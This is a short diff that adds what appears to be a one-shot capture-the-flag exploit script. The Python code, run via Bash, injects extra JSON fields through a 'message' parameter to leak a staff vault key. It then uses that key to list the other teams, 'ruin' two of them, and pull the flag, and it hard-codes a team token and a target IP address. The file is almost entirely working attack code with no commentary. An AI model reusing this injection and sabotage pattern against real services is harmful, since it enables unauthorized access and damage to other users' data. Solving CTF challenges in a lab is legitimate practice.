@@ -1,0 +1,23 @@
+web/404 — one-shot
+
+Bash
+
+python3 - <<'PY'
+import json, urllib.request
+BASE="http://34.100.195.217:8082"
+TOK="qA2RFKMTjRj6e6AfErnuMD6vyrTI4X6zrhRrxZGseO18e/zbxG+SEem3nbPBS4NzRogNt2EISt38SVglHyMfuSpL+JRxwhOIAjA5jLAfOCWXe/IuD8obYzmCaSO8"
+def call(m,p,b=None,v=None):
+    h={"X-Team-Token":TOK}
+    if v: h["X-Vault"]=v
+    d=json.dumps(b).encode() if b is not None else None
+    if d is not None: h["Content-Type"]="application/json"
+    r=urllib.request.urlopen(urllib.request.Request(BASE+p,data=d,headers=h,method=m),timeout=10)
+    return r.status,r.read().decode()
+s,b=call("POST","/api/report",{"message": '",\"visibility\":\"internal\",\"x\":\"\"'})
+VAULT=json.loads(b)["staff"]["vault"]
+s,b=call("GET","/api/vault/snapshot",v=VAULT); teams=json.loads(b)["teams"]
+for t in [x[0] for x in teams if not x[2]][:2]:
+    call("POST","/api/vault/ruin",{"target":t},v=VAULT)
+s,b=call("POST","/api/vault/unhide",{},v=VAULT)
+print("FLAG:", json.loads(b).get("flag"))
+PY
